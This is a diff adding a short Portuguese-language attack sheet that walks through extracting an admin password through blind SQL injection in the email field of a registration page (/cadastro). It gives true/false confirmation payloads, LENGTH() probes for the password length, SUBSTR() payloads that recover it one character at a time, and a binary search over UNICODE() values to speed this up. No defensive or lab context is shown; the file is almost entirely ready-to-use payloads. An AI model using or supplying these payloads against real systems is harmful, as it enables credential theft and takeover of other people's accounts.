@@ -1,0 +1,24 @@
+SEQUENCIA PARA DESCOBRIR SENHA COM BLIND SQL INJECTION
+Campo usado: email (tela de cadastro /cadastro)
+
+1) CONFIRMAR INJECAO
+admin@sistema.com' AND '1'='1      -> deve dar "email ja cadastrado" (true)
+admin@sistema.com' AND '1'='2      -> nao deve dar duplicado (false)
+
+2) DESCOBRIR TAMANHO DA SENHA
+admin@sistema.com' AND LENGTH(password)=10
+admin@sistema.com' AND LENGTH(password)=15
+admin@sistema.com' AND LENGTH(password)=18   -> quando der true, achou o tamanho
+
+3) DESCOBRIR CADA CARACTERE (posicao por posicao)
+admin@sistema.com' AND SUBSTR(password,1,1)='S
+admin@sistema.com' AND SUBSTR(password,2,1)='3
+admin@sistema.com' AND SUBSTR(password,3,1)='n
+admin@sistema.com' AND SUBSTR(password,4,1)='h
+admin@sistema.com' AND SUBSTR(password,5,1)='4
+(repetir trocando o numero da posicao ate completar todo o tamanho da senha)
+
+4) ACELERAR COM BUSCA BINARIA (ASCII)
+admin@sistema.com' AND UNICODE(SUBSTR(password,1,1)) > 77
+admin@sistema.com' AND UNICODE(SUBSTR(password,1,1)) > 83
+(ir cortando o intervalo ao meio ate achar o valor exato)
